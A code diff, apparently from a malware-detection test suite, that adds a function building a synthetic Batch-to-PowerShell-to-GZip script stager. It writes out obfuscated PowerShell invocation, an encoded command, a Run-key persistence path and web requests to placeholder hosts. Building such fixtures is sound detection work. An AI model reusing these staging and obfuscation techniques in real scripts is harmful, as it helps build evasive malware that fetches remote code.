@@ -2,6 +2,8 @@
 
 from __future__ import annotations
 
+import base64
+import gzip
 import hashlib
 import hmac
 import json
@@ -684,6 +686,30 @@ def build_ooxml_maldoc_fixture() -> bytes:
         zf.writestr("word/_rels/settings.xml.rels", settings_rels)
         zf.writestr("word/vbaProject.bin", _build_minimal_ole2_vba_blob())
     return buf.getvalue()
+
+
+def build_script_stager_fixture() -> bytes:
+    """Build an AV-safe synthetic multi-stage Batch -> PowerShell -> GZip script stager fixture."""
+    stage2 = (
+        '$cfg = ("https://{0}/sync/manifest.json" -f "stage2.example.invalid")\n'
+        '$reg = "HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run"\n'
+        '$fallback = "http://198.51.100.88/health"\n'
+        "Invoke-RestMethod -Uri $cfg\n"
+    )
+    gz_b64 = base64.b64encode(gzip.compress(stage2.encode("utf-8"), mtime=0)).decode("ascii")
+    ps_stage1 = (
+        f'$b=[Con`ve`rt]::From`Base64String("{gz_b64}"); '
+        "$m=New-Object IO.MemoryStream(,$b); "
+        "$g=New-Object IO.Compression.GZipStream($m,0); "
+        "(New-Object IO.StreamReader($g)).ReadToEnd()"
+    )
+    enc_cmd = base64.b64encode(ps_stage1.encode("utf-16-le")).decode("ascii")
+    bat = (
+        "@echo off\r\n"
+        'set "k=powXershell"\r\n'
+        f"%k:~0,3%%k:~4,7% -No^Profile -EncodedCommand {enc_cmd}\r\n"
+    )
+    return bat.encode("utf-8")
 
 
 
